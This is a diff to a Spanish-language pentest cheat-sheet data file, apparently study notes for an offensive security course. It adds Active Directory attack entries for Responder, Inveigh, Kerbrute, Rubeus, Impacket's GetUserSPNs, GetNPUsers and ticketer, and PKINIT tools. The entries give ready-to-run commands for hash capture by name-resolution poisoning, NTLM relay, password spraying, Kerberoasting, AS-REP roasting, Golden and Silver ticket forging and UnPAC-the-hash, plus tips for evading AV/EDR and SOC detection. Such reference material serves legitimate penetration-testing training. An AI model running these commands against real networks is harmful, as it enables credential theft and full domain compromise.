@@ -655,12 +655,17 @@ DATA.push(
   {title:"FTP Bounce (scan via FTP)", short:"-b para pivotar un escaneo", cmd:"nmap -Pn -v -n -p80 -b anonymous:password@{{RHOST}} {{PIVOT_HOST}}",
    info:"Abusa del comando PORT para que el FTP escanee un host interno no expuesto. El login anonimo (<b>anonymous</b>, sin password) es una mala configuracion comun.", examples:[], source:"CPTS - Common Services"}
  ]},
-{name:"Responder", phase:"exploit", os:["Linux"], mitre:"TA0006 / T1557.001", approach:["credenciales"], source:"CPTS - Common Services",
- short:"Escucha y responde consultas de resolucion de nombres fallidas (LLMNR/NBT-NS/mDNS), suplantando el host para capturar hashes NetNTLM.",
- cmd:"sudo responder -I tun0",
+{name:"Responder", phase:"exploit", os:["Linux"], mitre:"TA0006 / T1557.001", approach:["credenciales"], ambito:"red", source:"CPTS - Common Services + CPTS - Active Directory Enumeration & Attacks",
+ short:"Escucha y responde consultas de resolucion de nombres fallidas (LLMNR/NBT-NS/mDNS/WPAD), suplantando el host preguntado para capturar hashes NetNTLM. Explota la cadena de fallback de Windows: DNS falla -> LLMNR -> NBT-NS, preguntando en voz alta a toda la subred.",
+ cmd:"sudo responder -I tun0 -wf",
+ help:"responder -h · man responder",
  subs:[
-  {title:"Crackear lo capturado", short:"hashes en /usr/share/responder/logs", cmd:"hashcat -m 5600 hash.txt {{WORDLIST}}",
-   info:"Los hashes NetNTLMv2 (modo <b>5600</b>) se crackean offline o se relayan con <b>impacket-ntlmrelayx</b>. Multiples hashes por cuenta = salting por reto, es normal.", examples:["impacket-ntlmrelayx --no-http-server -smb2support -t {{PIVOT_HOST}}"], source:"CPTS - Common Services"}
+  {title:"Flags principales (-I -w -f)", short:"interfaz, WPAD falso, fingerprint", cmd:"sudo responder -I tun0 -wf",
+   info:"<b>-I</b>: interfaz de red donde escucha (ej. <b>tun0</b> en un VPN de pentest). <b>-w</b>: activa el servidor WPAD falso (proxy auto-config), otro vector de captura ademas de LLMNR/NBT-NS. <b>-f</b>: hace fingerprinting a los hosts que mandan las consultas (SO, version).", examples:["sudo responder -I tun0 -wf"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Donde quedan los hashes y logs", short:"/usr/share/responder/logs/", cmd:"ls /usr/share/responder/logs/",
+   info:"Los hashes capturados se guardan con el formato <b>(MODULO)-(TIPO_HASH)-(IP_CLIENTE).txt</b>, ej. <b>SMB-NTLMv2-SSP-172.16.5.25.txt</b>. Logs de sesion en la misma carpeta: <b>Responder-Session.log</b>, <b>Poisoners-Session.log</b>, <b>Analyzer-Session.log</b>, <b>Config-Responder.log</b>.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Crackear lo capturado", short:"hashcat -m 5600 = NetNTLMv2", cmd:"hashcat -m 5600 archivo.txt /usr/share/wordlists/rockyou.txt",
+   info:"Los hashes NetNTLMv2 (modo <b>5600</b>) se crackean offline o se relayan en vivo con <b>impacket-ntlmrelayx</b> antes de que expire el challenge. Multiples hashes por cuenta = salting por reto de autenticacion, es normal. <b>NetNTLMv2 no sirve para Pass-the-Hash</b> directo (no es el hash de la contrasena, sino un challenge-response); hay que crackearlo o relayearlo.", examples:["impacket-ntlmrelayx --no-http-server -smb2support -t {{PIVOT_HOST}}"], source:"CPTS - Common Services"}
  ]},
 {name:"SQL Injection (fundamentos)", phase:"exploit", os:["Multiplataforma"], mitre:"TA0001 / T1190", approach:["intrusion","analisis"], source:"CPTS - SQLi + notas",
  short:"Inyeccion de SQL por falta de saneamiento de la entrada: bypass de autenticacion, extraccion de datos y, en algunos motores, ejecucion de comandos.",
@@ -835,14 +840,20 @@ DATA.push(
 <script>
 /* ===================== PASSWORD ATTACKS (ampliacion) ===================== */
 DATA.push(
-{name:"Kerbrute", phase:"exploit", os:["Windows"], mitre:"TA0006 / T1110.003, T1087.002", approach:["credenciales","reconocimiento"], source:"CPTS - Password Attacks",
- short:"Enumeracion de usuarios validos de dominio, password spraying y brute via Kerberos (pre-auth), sin generar logons fallidos ruidosos (evento 4768).",
- cmd:"kerbrute userenum --dc {{RHOST}} --domain {{DOMAIN}} usernames.txt",
+{name:"Kerbrute", phase:"exploit", os:["Linux","Windows"], mitre:"TA0006 / T1110.003, T1087.002", approach:["credenciales","reconocimiento"], ambito:"red", source:"CPTS - Password Attacks + CPTS - Active Directory Enumeration & Attacks",
+ short:"Enumera usuarios validos de un dominio y ataca credenciales (password spray, brute por usuario, brute force completo) abusando de la pre-autenticacion Kerberos (AS-REQ), sin generar logons fallidos tradicionales (evento 4625).",
+ cmd:"kerbrute userenum -d {{DOMAIN}} --dc {{RHOST}} usuarios.txt",
  subs:[
-  {title:"Enumerar usuarios validos", short:"confirma convencion de nombres", cmd:"kerbrute userenum --dc {{RHOST}} --domain {{DOMAIN}} usernames.txt",
-   info:"Antes de adivinar contrasenas conviene confirmar que los usuarios existen. Genera la lista con <b>username-anarchy</b> a partir de nombres de empleados (OSINT). Devuelve 'VALID USERNAME'.", examples:["./username-anarchy John Marston > usernames.txt"], source:"CPTS - Password Attacks"},
-  {title:"Password spraying (NetExec)", short:"una password a muchos usuarios", cmd:"netexec smb {{RHOST}} -u usernames.txt -p /usr/share/wordlists/fasttrack.txt",
-   info:"Tras validar usuarios, rocia una o pocas contrasenas comunes. <b>Cuidado con el account lockout</b>: respeta el umbral del dominio (2-3 intentos, esperar 30-60 min).", examples:["kerbrute passwordspray --dc {{RHOST}} --domain {{DOMAIN}} users.txt 'Welcome1'"], source:"CPTS - Password Attacks"}
+  {title:"Mecanismo: pre-autenticacion Kerberos (AS-REQ)", short:"por que es mas sigiloso que SMB/LDAP brute force", cmd:"# AS-REQ al KDC, sin tocar SMB/LDAP",
+   info:"Kerbrute manda un <b>AS-REQ</b> (solicitud inicial de TGT) al KDC por cada combinacion. El KDC responde distinto segun el caso: <b>PRINCIPAL UNKNOWN</b> = el usuario no existe; <b>PREAUTH_FAILED</b> = el usuario existe pero la contrasena es incorrecta; <b>AS-REP valido</b> = usuario y contrasena correctos. Esto permite distinguir los tres estados sin necesitar autenticarse por SMB/LDAP/WinRM. Ademas, estos fallos de pre-autenticacion generan el evento <b>4768</b> (y 4771) con un codigo de error, no el clasico evento <b>4625</b> de 'logon fallido' que vigilan la mayoria de SOCs, por lo que es sensiblemente mas sigiloso que un brute force clasico contra SMB.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"userenum - enumerar usuarios validos", short:"confirma que usuarios existen en el dominio", cmd:"kerbrute userenum -d {{DOMAIN}} --dc {{RHOST}} usuarios.txt",
+   info:"Antes de atacar contrasenas conviene confirmar que los usuarios existen. <b>-d</b>/<b>--domain</b>: dominio FQDN. <b>--dc</b>: IP del Domain Controller (evita depender de resolucion DNS). <b>usuarios.txt</b>: wordlist de candidatos, generable con <b>username-anarchy</b> a partir de nombres de empleados (OSINT). <b>-o</b> guarda la salida. Devuelve 'VALID USERNAME' por cada hit.", examples:["kerbrute userenum -d INLANEFREIGHT.LOCAL --dc 172.16.5.5 jsmith.txt -o valid_ad_users","./username-anarchy John Marston > usuarios.txt"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"passwordspray - una contrasena, muchos usuarios", short:"rocia una contrasena comun contra usuarios ya validados", cmd:"kerbrute passwordspray -d {{DOMAIN}} --dc {{RHOST}} usuarios.txt '<CONTRASENA>'",
+   info:"Prueba <b>una unica contrasena</b> contra toda la lista de usuarios validos (salida de userenum). Es el modo mas usado en engagements reales porque minimiza el riesgo de lockout: cada usuario solo recibe un intento. <b>Cuidado con el account lockout</b>: aun con un solo intento por usuario, si se repite varias veces con distintas contrasenas en poco tiempo se puede superar el umbral del dominio (tipicamente 3-5 intentos en 15-30 min) — espaciar los intentos.", examples:["kerbrute passwordspray -d INLANEFREIGHT.LOCAL --dc 172.16.5.5 valid_users.txt 'Welcome1'"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"bruteuser - muchas contrasenas, un usuario", short:"brute force clasico contra una sola cuenta", cmd:"kerbrute bruteuser -d {{DOMAIN}} --dc {{RHOST}} contrasenas.txt <usuario>",
+   info:"Prueba una wordlist completa de contrasenas contra <b>un unico usuario</b>. Es el modo con mayor riesgo de <b>account lockout</b> de los cuatro (todos los intentos caen sobre la misma cuenta) — usar solo cuando se tiene certeza de que la cuenta no tiene politica de bloqueo (ej. cuentas de servicio excluidas) o en labs sin lockout.", examples:["kerbrute bruteuser -d INLANEFREIGHT.LOCAL --dc 172.16.5.5 rockyou.txt jsmith"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"bruteforce - combolist usuario:contrasena", short:"el modo mas agresivo, una linea = un intento completo", cmd:"kerbrute bruteforce -d {{DOMAIN}} --dc {{RHOST}} combolist.txt",
+   info:"Recibe un <b>combolist.txt</b> con formato <b>usuario:contrasena</b> por linea y prueba cada par exactamente una vez. Es el modo mas ruidoso y con mas probabilidad de lockout masivo si la combolist no esta curada (ej. leaks de credenciales reutilizadas). Flags transversales utiles en los 4 modos: <b>-t</b> controla el numero de threads (bajarlo reduce la velocidad de intentos y el riesgo de lockout/deteccion), y <b>--safe</b> detiene el ataque automaticamente en el primer indicio de bloqueo de cuenta en vez de seguir y bloquear el resto del dominio.", examples:["kerbrute bruteforce -d INLANEFREIGHT.LOCAL --dc 172.16.5.5 combolist.txt -t 5 --safe"], source:"CPTS - Active Directory Enumeration & Attacks"}
  ]},
 {name:"Attacking LSASS", phase:"actions", os:["Windows"], mitre:"TA0006 / T1003.001", approach:["credenciales","post-explotacion"], source:"CPTS - Password Attacks",
  short:"Vuelca la memoria del proceso LSASS (donde se cachean credenciales de sesiones activas) y extrae hashes/secretos offline con pypykatz o mimikatz.",
@@ -1020,6 +1031,112 @@ DATA.push(
    info:"<b>GLIBC_x.xx not found</b> al correr el agente = compilado dinamico con una glibc mas nueva que la del destino — recompilar con <b>CGO_ENABLED=0</b> o usar el binario precompilado del release. <b>Ping no responde tras autoroute/start:</b> confirmar que se selecciono la sesion correcta (interfaces <b>ens*</b> son Linux, <b>Ethernet*</b> son Windows), que la ruta no quedo en 'Pending' en <b>interface_list</b> (si quedo, agregarla a mano con <b>sudo ip route add</b>), usar un prefijo mas especifico (<b>/24</b>) si dos agentes comparten el mismo prefijo <b>/16</b>, y si el ICMP no responde pero la ruta esta bien, probar con TCP (<b>nmap -sT -Pn --unprivileged -p445</b>) porque el agente sin privilegios de admin en Windows puede no forjar ICMP crudo aunque el tunel funcione para TCP. <b>'address already in use' en listener_add:</b> un listener 'huerfano' quedo bindeado tras una reconexion — usar un puerto distinto en vez de pelear por liberar el anterior. <b>WebCmdletIEDomNotSupportedException en Invoke-WebRequest:</b> siempre usar <b>-OutFile</b> para evitar que intente parsear la respuesta como DOM de Internet Explorer. <b>El agente no sobrevive al cerrar la sesion SSH en Windows</b> (Win32-OpenSSH mata el Job Object completo al cerrar sesion) — lanzarlo desacoplado con <b>wmic process call create</b> o con una tarea programada de un solo disparo (<b>schtasks /create ... /sc once</b>).", examples:["sudo ip route add 172.16.6.0/24 dev ligolo_level_2","wmic process call create \"C:\\agent.exe -connect {{LHOST}}:11601 -ignore-cert\""], source:"CPTS - Pivoting"}
  ]}
 );
+DATA.push(
+{name:"Ping Sweep", phase:"recon", os:["Linux"], mitre:"TA0043 / T1595.001, T1018", approach:["reconocimiento"], ambito:"red", source:"CPTS - Network Enumeration",
+ short:"Descubre hosts vivos en una subred completa enviando ICMP echo request a cada IP antes de escanear puertos en detalle. Dos variantes: un bucle bash manual con ping, o fping (mas rapido, soporta rango CIDR).",
+ cmd:"for i in {1..254}; do (ping -c 1 172.16.5.$i | grep \"bytes from\" &) ;done",
+ help:"fping -h · man fping",
+ subs:[
+  {title:"Bucle en bash (sin herramientas extra)", short:"ping -c1 en paralelo por host, filtrando solo los vivos", cmd:"for i in {1..254}; do (ping -c 1 172.16.5.$i | grep \"bytes from\" &) ;done",
+   info:"<b>for i in {1..254}</b>: recorre cada host del tercer octeto de la subred (asume mascara /24, hosts .1 a .254). <b>ping -c 1</b>: envia un unico paquete ICMP echo request por host, evitando esperar varios segundos por host si no responde. <b>grep \"bytes from\"</b>: filtra la salida y solo muestra lineas de respuestas exitosas, ocultando 'Destination Host Unreachable' o timeouts. El <b>&</b> al final de cada subshell <b>(...)&</b> lo manda a segundo plano, logrando que los 254 pings se disparen casi simultaneamente en paralelo en vez de uno por uno (lo que tardaria varios minutos en serie).", examples:["for i in {1..254}; do (ping -c 1 172.16.5.$i | grep \"bytes from\" &) ;done"], source:"CPTS - Network Enumeration"},
+  {title:"fping - barrido nativo con rango CIDR", short:"mas rapido, soporta notacion CIDR y resumen", cmd:"fping -asgq 172.16.5.0/23",
+   info:"<b>fping</b> esta disenado especificamente para hacer ping a muchos hosts a la vez (a diferencia de ping, que es host-a-host). <b>-a</b>: muestra solo los hosts que respondieron (alive), ocultando los caidos. <b>-s</b>: imprime estadisticas de resumen al final (cuantos vivos, cuantos caidos, tiempo total). <b>-g</b>: genera automaticamente el rango de IPs a partir de la notacion CIDR (o un rango inicio-fin). <b>-q</b>: modo silencioso, no muestra el resultado de cada ping individual, solo el resumen final. <b>172.16.5.0/23</b> cubre un rango mas amplio que un /24 (dos bloques /24 completos), evitando correr el barrido subred por subred.", examples:["fping -asgq 172.16.5.0/23","fping -asgq 172.16.5.0/24"], source:"CPTS - Network Enumeration"},
+  {title:"Limitaciones y complemento", short:"ICMP puede estar filtrado; no asumir host caido solo por no responder", cmd:"nmap -sn 172.16.5.0/24",
+   info:"Un ping sweep depende de que el firewall del host permita ICMP echo; muchas configuraciones (sobre todo Windows con firewall por defecto) bloquean ICMP pero igual tienen puertos TCP abiertos. Por eso un host que no responde al ping sweep <b>no debe descartarse como caido</b> sin antes intentar otros metodos de descubrimiento (ej. <b>nmap -sn</b>, que ademas de ICMP prueba ARP en la red local, TCP SYN a puertos comunes como 443/80, y ACK).", examples:["nmap -sn 172.16.5.0/24"], source:"CPTS - Network Enumeration"}
+ ]},
+{name:"Rubeus", phase:"actions", os:["Windows"], mitre:"TA0006 / T1558.003, T1558.004, T1550.003", approach:["credenciales","movimiento-lateral","post-explotacion"], ambito:"host", source:"CPTS - Active Directory Enumeration & Attacks",
+ short:"Toolkit en C# para interactuar con Kerberos en Windows: kerberoasting, AS-REP roasting, solicitar/renovar/pasar tickets (TGT/TGS) y ataques de delegacion. El equivalente Windows a los scripts .py de Impacket.",
+ cmd:"Rubeus.exe kerberoast /outfile:hashes.txt",
+ help:"Rubeus.exe (sin args muestra el menu de comandos)",
+ subs:[
+  {title:"Kerberoasting", short:"pide TGS de cuentas con SPN y vuelca hashes crackeables", cmd:"Rubeus.exe kerberoast /outfile:hashes.txt",
+   info:"Solicita un Service Ticket (TGS) para cada cuenta con un SPN registrado (tipicas cuentas de servicio) y extrae la porcion cifrada con la clave del servicio, crackeable offline con <b>hashcat -m 13100</b>. Equivalente a <b>GetUserSPNs.py</b> de Impacket pero ejecutado desde Windows con el contexto de la sesion actual (no necesita conocer la contrasena, solo un usuario de dominio autenticado).", examples:["hashcat -m 13100 hashes.txt {{WORDLIST}}"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"AS-REP Roasting", short:"cuentas sin preauth Kerberos obligatoria", cmd:"Rubeus.exe asreproast /outfile:asrep_hashes.txt",
+   info:"Ataca cuentas con el flag <b>DONT_REQ_PREAUTH</b> activo: no requieren probar la contrasena antes de recibir un TGT cifrado, por lo que se puede pedir uno sin credenciales y crackearlo offline (<b>hashcat -m 18200</b>). Equivalente a <b>GetNPUsers.py</b>.", examples:["hashcat -m 18200 asrep_hashes.txt {{WORDLIST}}"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Pass-the-Ticket: dump y renovacion", short:"dump /nowrap, asktgt, renew", cmd:"Rubeus.exe dump /nowrap",
+   info:"<b>dump /nowrap</b> extrae los tickets Kerberos de la sesion actual en base64 (sin saltos de linea), listo para reinyectar con <b>ptt</b> en otra sesion. <b>asktgt /user:X /rc4:HASH</b> forja un TGT a partir de un hash NTLM/AES (OverPass-the-Hash). <b>renew /ticket:BASE64</b> renueva un TGT antes de que expire sin volver a autenticar.", examples:["Rubeus.exe asktgt /user:julio /rc4:<NTLM_HASH> /domain:{{DOMAIN}} /ptt","Rubeus.exe renew /ticket:<base64_TGT> /ptt"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Troubleshooting / notas", short:"AV/EDR flaggean Rubeus; preferir compilacion propia", cmd:"# Compilar Rubeus propio o cargarlo en memoria",
+   info:"Rubeus es ampliamente firmado por AV/EDR por su uso extendido en red teams; compilarlo desde el codigo fuente (cambiando namespaces/strings) o cargarlo en memoria (ej. via Cobalt Strike execute-assembly) reduce la deteccion. <b>/domain</b> y <b>/dc</b> son necesarios si el host no esta unido al dominio objetivo o para apuntar a un DC especifico.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"}
+ ]},
+{name:"GetUserSPNs.py", phase:"exploit", os:["Linux"], mitre:"TA0006 / T1558.003", approach:["credenciales","intrusion"], ambito:"red", source:"CPTS - Active Directory Enumeration & Attacks",
+ short:"Script de Impacket que enumera cuentas de dominio con SPN (cuentas de servicio) y solicita sus TGS para crackearlos offline (Kerberoasting), desde Linux con credenciales de un usuario de dominio.",
+ cmd:"GetUserSPNs.py {{DOMAIN}}/{{TARGET_USER}} -dc-ip {{RHOST}} -request",
+ help:"GetUserSPNs.py -h",
+ subs:[
+  {title:"Enumerar cuentas con SPN", short:"sin volcar hashes, solo listar", cmd:"GetUserSPNs.py {{DOMAIN}}/{{TARGET_USER}} -dc-ip {{RHOST}}",
+   info:"Sin <b>-request</b> solo lista las cuentas con SPN registrado (candidatas a kerberoasting) y su metadata (ultimo cambio de contrasena, grupos). Pide la contrasena del usuario de forma interactiva, o se puede pasar con <b>-hashes</b>/<b>-no-pass</b>.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Solicitar y volcar hashes (-request)", short:"TGS listo para hashcat -m 13100", cmd:"GetUserSPNs.py {{DOMAIN}}/{{TARGET_USER}} -dc-ip {{RHOST}} -request -outputfile spn_hashes.txt",
+   info:"<b>-request</b> pide un TGS real para cada SPN encontrado y lo formatea directamente como hash crackeable. <b>-outputfile</b> guarda el resultado. El formato de salida es compatible con <b>hashcat -m 13100</b> o <b>john --format=krb5tgs</b>.", examples:["hashcat -m 13100 spn_hashes.txt {{WORDLIST}}"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Autenticacion alternativa", short:"hash NTLM en vez de contrasena, o ticket Kerberos", cmd:"GetUserSPNs.py {{DOMAIN}}/{{TARGET_USER}} -hashes :<NTLM_HASH> -dc-ip {{RHOST}} -request",
+   info:"Acepta <b>-hashes LM:NT</b> (Pass-the-Hash) o <b>-k -no-pass</b> con un ccache Kerberos ya cacheado (variable <b>KRB5CCNAME</b>), sin necesitar la contrasena en texto plano en ningun momento.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"}
+ ]},
+{name:"GetNPUsers.py", phase:"exploit", os:["Linux"], mitre:"TA0006 / T1558.004", approach:["credenciales","intrusion"], ambito:"red", source:"CPTS - Active Directory Enumeration & Attacks",
+ short:"Script de Impacket para AS-REP Roasting: identifica y pide TGT de cuentas con pre-autenticacion Kerberos deshabilitada (DONT_REQ_PREAUTH), sin necesitar ninguna credencial valida.",
+ cmd:"GetNPUsers.py {{DOMAIN}}/ -dc-ip {{RHOST}} -usersfile usuarios.txt -format hashcat -outputfile asrep_hashes.txt",
+ help:"GetNPUsers.py -h",
+ subs:[
+  {title:"Enumeracion sin credenciales", short:"solo necesita una lista de usuarios validos", cmd:"GetNPUsers.py {{DOMAIN}}/ -dc-ip {{RHOST}} -usersfile usuarios.txt -format hashcat -outputfile asrep_hashes.txt",
+   info:"A diferencia de Kerberoasting, este ataque <b>no requiere autenticarse</b>: basta con una lista de nombres de usuario (obtenida con Kerbrute/username-anarchy). El KDC responde con un TGT cifrado para cada cuenta vulnerable sin pedir contrasena.", examples:["hashcat -m 18200 asrep_hashes.txt {{WORDLIST}}"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Con credenciales (enumeracion LDAP)", short:"detecta automaticamente el flag en todo el dominio", cmd:"GetNPUsers.py {{DOMAIN}}/{{TARGET_USER}} -dc-ip {{RHOST}} -request",
+   info:"Si ya se dispone de credenciales de dominio validas, GetNPUsers puede consultar LDAP directamente y <b>enumerar automaticamente</b> todas las cuentas con <b>DONT_REQ_PREAUTH</b> activo, sin depender de una wordlist de usuarios preexistente.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Por que ocurre (causa raiz)", short:"flag UAC mal configurado, no una falla del protocolo", cmd:"# UserAccountControl: DONT_REQ_PREAUTH",
+   info:"El flag se activo historicamente para compatibilidad con implementaciones antiguas de Kerberos que no soportaban pre-autenticacion. En AD moderno casi nunca deberia estar activo manualmente — es una mala configuracion a buscar y corregir (deshabilitar el flag) como parte del hardening.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"}
+ ]},
+{name:"ticketer.py", phase:"actions", os:["Linux"], mitre:"TA0003 / T1558.001, T1558.002", approach:["movimiento-lateral","credenciales"], ambito:"host", source:"CPTS - Active Directory Enumeration & Attacks",
+ short:"Script de Impacket para forjar tickets Kerberos (Golden Ticket con el hash de krbtgt, o Silver Ticket con el hash de una cuenta de servicio), dando acceso persistente al dominio sin pasar por el KDC.",
+ cmd:"ticketer.py -nthash <HASH_KRBTGT> -domain-sid <SID_DOMINIO> -domain {{DOMAIN}} {{TARGET_USER}}",
+ help:"ticketer.py -h",
+ subs:[
+  {title:"Golden Ticket (krbtgt)", short:"TGT valido para cualquier usuario, firmado por krbtgt", cmd:"ticketer.py -nthash <HASH_KRBTGT> -domain-sid <SID_DOMINIO> -domain {{DOMAIN}} {{TARGET_USER}}",
+   info:"Con el hash NTLM de la cuenta <b>krbtgt</b> (robada tipicamente via DCSync/secretsdump como Domain Admin) se puede forjar un TGT valido para cualquier usuario (incluso inexistente), con los grupos/privilegios que se especifiquen, sin tocar al KDC hasta que se usa el ticket. Requiere el <b>SID del dominio</b> (obtenible con <b>lookupsid.py</b> o <b>whoami /user</b>).", examples:["export KRB5CCNAME=julio.ccache","klist"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Silver Ticket (cuenta de servicio)", short:"TGS falsificado para un servicio especifico, sin tocar al KDC", cmd:"ticketer.py -nthash <HASH_SERVICIO> -domain-sid <SID_DOMINIO> -domain {{DOMAIN}} -spn CIFS/{{RHOST}} {{TARGET_USER}}",
+   info:"Con el hash NTLM de una cuenta de servicio (ej. la cuenta de maquina de un servidor) se forja directamente un TGS para ese SPN, <b>sin interactuar con el KDC en ningun momento</b> — mas sigiloso que Golden Ticket pero limitado a un unico servicio/SPN.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Uso del ticket forjado", short:"exportar a KRB5CCNAME y usar con herramientas -k", cmd:"export KRB5CCNAME=$(pwd)/<usuario>.ccache",
+   info:"El .ccache generado se usa con <b>-k -no-pass</b> en herramientas de Impacket (<b>psexec.py</b>, <b>secretsdump.py</b>) o con <b>klist</b>/<b>kinit</b> para inyectarlo en una sesion Kerberos real.", examples:["impacket-psexec {{DOMAIN}}/{{TARGET_USER}}@{{RHOST}} -k -no-pass"], source:"CPTS - Active Directory Enumeration & Attacks"}
+ ]},
+{name:"gettgtpkinit.py", phase:"actions", os:["Linux"], mitre:"TA0006 / T1649", approach:["credenciales","movimiento-lateral"], ambito:"host", source:"CPTS - Active Directory Enumeration & Attacks",
+ short:"Script de Impacket/PKINITtools que solicita un TGT usando un certificado (PKINIT) en vez de una contrasena o hash — clave para abusar certificados robados o mal emitidos (ataques ESC de AD CS).",
+ cmd:"gettgtpkinit.py -cert-pfx cert.pfx -pfx-pass <PASS> {{DOMAIN}}/{{TARGET_USER}} ticket.ccache",
+ help:"gettgtpkinit.py -h",
+ subs:[
+  {title:"TGT desde un certificado robado/emitido", short:"PKINIT en lugar de contrasena/hash", cmd:"gettgtpkinit.py -cert-pfx cert.pfx -pfx-pass <PASS> {{DOMAIN}}/{{TARGET_USER}} ticket.ccache",
+   info:"Usa un certificado (.pfx, por ejemplo obtenido explotando una plantilla vulnerable de AD CS tipo ESC1) para autenticarse directamente contra Kerberos via <b>PKINIT</b>, sin necesitar la contrasena del usuario. El TGT resultante se guarda como <b>ticket.ccache</b>.", examples:["export KRB5CCNAME=$(pwd)/ticket.ccache"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Uso del TGT obtenido", short:"con KRB5CCNAME en otras herramientas Impacket", cmd:"export KRB5CCNAME=$(pwd)/ticket.ccache",
+   info:"Una vez exportado en <b>KRB5CCNAME</b>, el ticket se usa como cualquier otro TGT valido: <b>psexec.py -k -no-pass</b>, <b>secretsdump.py -k -no-pass</b>, etc.", examples:["impacket-secretsdump -k -no-pass {{DOMAIN}}/{{TARGET_USER}}@{{RHOST}}"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Combinacion con getnthash.py", short:"de certificado a hash NT (UnPAC the hash)", cmd:"getnthash.py -key <SESSION_KEY> {{DOMAIN}}/{{TARGET_USER}}",
+   info:"gettgtpkinit entrega tambien la <b>session key</b> del TGT, que <b>getnthash.py</b> usa para extraer el hash NT equivalente del usuario (tecnica UnPAC-the-hash), permitiendo pasar de 'tengo un certificado' a 'tengo el hash NTLM' para Pass-the-Hash clasico.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"}
+ ]},
+{name:"getnthash.py", phase:"actions", os:["Linux"], mitre:"TA0006 / T1649, T1003", approach:["credenciales"], ambito:"host", source:"CPTS - Active Directory Enumeration & Attacks",
+ short:"Script de Impacket/PKINITtools que implementa UnPAC-the-Hash: usa la session key de un TGT obtenido via PKINIT (certificado) para derivar el hash NT equivalente del usuario, sin DCSync ni acceso a NTDS.dit.",
+ cmd:"getnthash.py -key <SESSION_KEY_U2U> {{DOMAIN}}/{{TARGET_USER}}",
+ help:"getnthash.py -h",
+ subs:[
+  {title:"UnPAC-the-Hash", short:"de un certificado/TGT a un hash NT clasico", cmd:"getnthash.py -key <SESSION_KEY_U2U> {{DOMAIN}}/{{TARGET_USER}}",
+   info:"Aprovecha que el PAC (Privilege Attribute Certificate) incluido en un ticket U2U contiene el hash NT del usuario cifrado con la session key del TGT. Si el TGT se obtuvo via PKINIT (certificado, con <b>gettgtpkinit.py</b>), esta tecnica permite recuperar el <b>hash NTLM equivalente</b> sin necesitar privilegios de Domain Admin ni DCSync.", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Flujo completo tipico (ESC -> hash)", short:"gettgtpkinit -> getnthash -> Pass-the-Hash", cmd:"# 1) gettgtpkinit.py (TGT+session key) -> 2) getnthash.py (hash NT) -> 3) PtH",
+   info:"Flujo tipico tras abusar una plantilla de certificado vulnerable (AD CS ESC1/ESC8): obtener certificado -> <b>gettgtpkinit.py</b> para el TGT y la session key -> <b>getnthash.py</b> para el hash NT -> usar ese hash con <b>netexec</b>/<b>evil-winrm</b> (Pass-the-Hash) en herramientas que no soportan autenticacion por certificado directamente.", examples:["netexec smb {{RHOST}} -u {{TARGET_USER}} -H <NTLM_HASH>"], source:"CPTS - Active Directory Enumeration & Attacks"}
+ ]}
+);
+DATA.push(
+{name:"Inveigh", phase:"exploit", os:["Windows"], mitre:"TA0006 / T1557.001", approach:["credenciales"], ambito:"red", source:"CPTS - Active Directory Enumeration & Attacks",
+ short:"Equivalente a Responder para Windows: envenena LLMNR/NBT-NS/mDNS/DNS y captura hashes via SMB/HTTP/HTTPS. Dos versiones: Inveigh.ps1 (PowerShell) e InveighZero (Inveigh.exe, C#, ya compilado).",
+ cmd:"Invoke-Inveigh -LLMNR Y -NBNS Y -mDNS Y -DNS Y -SMB Y -HTTP Y -HTTPS Y -ConsoleOutput Y -FileOutput Y",
+ help:"Get-Help Invoke-Inveigh -Full · Get-Help Invoke-Inveigh -Examples",
+ subs:[
+  {title:"Requisito critico: PowerShell elevado", short:"sin admin, SMB Capture se desactiva en silencio", cmd:"# Ejecutar PowerShell como Administrador antes de Import-Module",
+   info:"Si la consola no esta elevada, Inveigh lo avisa con <b>WARNING: [!] Elevated Privilege Mode = Disabled</b> y desactiva automaticamente funciones que requieren privilegios, sobre todo <b>SMB Capture</b>, sin importar que se pase <b>-SMB Y</b> explicitamente en el comando (no da error, simplemente queda deshabilitado).", examples:[], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Comando completo (todos los spoofers)", short:"LLMNR+NBNS+mDNS+DNS+SMB+HTTP(S)", cmd:"Invoke-Inveigh -LLMNR Y -NBNS Y -mDNS Y -DNS Y -SMB Y -HTTP Y -HTTPS Y -ConsoleOutput Y -FileOutput Y",
+   info:"<b>-LLMNR Y</b> / <b>-NBNS Y</b>: spoofing de LLMNR y NBT-NS. <b>-mDNS Y</b>: spoofing de mDNS (deshabilitado por defecto). <b>-DNS Y</b>: spoofing de DNS. <b>-SMB Y</b>: captura de hashes via SMB (requiere PowerShell elevado). <b>-HTTP Y</b>/<b>-HTTPS Y</b>: captura via HTTP/HTTPS (HTTPS deshabilitado por defecto). <b>-ConsoleOutput Y</b>/<b>-FileOutput Y</b>: muestra y guarda la salida.", examples:["Import-Module .\\Inveigh.ps1"], source:"CPTS - Active Directory Enumeration & Attacks"},
+  {title:"Caveat puerto 445 (SMB ocupado)", short:"el servicio 'Server' nativo bloquea el puerto", cmd:"Stop-Service -Name \"Server\" -Force",
